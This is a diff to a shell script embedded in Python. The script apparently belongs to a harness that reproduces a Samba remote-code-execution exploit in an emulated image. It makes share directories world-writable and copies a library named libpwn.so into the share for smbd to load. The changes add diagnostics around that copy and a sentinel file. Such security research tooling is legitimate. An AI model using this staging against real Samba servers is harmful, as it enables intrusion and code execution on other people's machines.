@@ -907,7 +907,9 @@ mkdir -p /scratch/share /scratch/p6-tmp /scratch/p6-ipc /scratch/p6-cores /scrat
 # pass smbd's STRICT dir checks (mode-0700 self-owned) and the blanket
 # chmod 0777 (run 63) made every one of them 'mkdir failed' at startup
 chmod 0777 /scratch/share /scratch/p6-tmp /scratch/p6-ipc
-cp /bin/libpwn.so /scratch/share/libpwn.so
+cp /bin/libpwn.so /scratch/share/libpwn.so 2>/scratch/cp.err
+echo "$?" > /scratch/cp.rc
+df -k /scratch/share | tail -1 | cut -c1-30 > /scratch/cp.df
 # run 102's verdict: the dlopen RAN and failed 'file too short' - publish
 # both sizes (byte-exactness evidence: the staged binary vs the share copy)
 echo "p6s-S $(stat -c %s /bin/libpwn.so /scratch/share/libpwn.so 2>&1 | tr '\n' ' ' | cut -c1-40)" > /dev/console
@@ -945,7 +947,7 @@ printf 'P6K ' >> /scratch/rce-sentinel
 # run 103: the p6s-S console line drowned in the 12-line keep window - the
 # byte sizes ride the SENTINEL instead (B=image payload, C=share copy; the
 # loader verdict itself rides the p6n console lines, run 102)
-printf 'B:%s C:%s ' "$(stat -c %s /bin/libpwn.so 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn.so 2>/dev/null)" >> /scratch/rce-sentinel
+printf 'B:%s C:%s CP:%s/%s ' "$(stat -c %s /bin/libpwn.so 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn.so 2>/dev/null)" "$(cat /scratch/cp.rc 2>/dev/null)" "$(head -c 25 /scratch/cp.err 2>/dev/null)" >> /scratch/rce-sentinel
 sleep 60
 """
 P6_PASSWD = (b"root:x:0:0:root:/root:/bin/false\n"
